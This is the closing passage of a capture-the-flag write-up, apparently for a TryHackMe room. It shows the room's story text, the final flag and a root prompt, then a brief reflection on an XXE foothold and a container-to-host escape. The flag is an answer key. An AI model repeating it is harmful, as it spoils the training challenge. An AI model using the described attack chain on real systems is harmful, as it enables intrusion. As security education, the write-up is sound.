+You were looking at the tree and it was clearly magical, but you could see that the farther you went from the root, the weaker the magical energy.
+So the energy was clearly coming from the bottom, so you saw that the soil was soft, different from the rest of the cave, so you dug down.
+After digging for some time, you realized that the root stopped getting thinner, in fact it was getting thicker and thicker.
+Suddently the gravity started changing and you grabbed the nearest thing you could get a hold of, now what was up was down.
+And when you looked up you saw the same tree, but now you can see the sun, you&#39;re finally in the outside.
+
+Flag:THM{digging_down_then_digging_up}
+root@outside:/root#</code></pre>
+<h2>What I took away</h2><p>The main turning point was recognizing that the web app XML parser trusted external entities. Once I could read local files, the source and story clues gave me a way to chain the foothold into later account transitions. I checked permissions and process behavior at each stage, especially when the path moved from the game service into the container and then out to the host.</p><p>That finished the room with the final flag recorded in the last info file.</p></article></section></main><footer class="site-footer"><div class="container"><p>Yoinked by Yoinkas | Security writeups</p></div></footer></body></html>
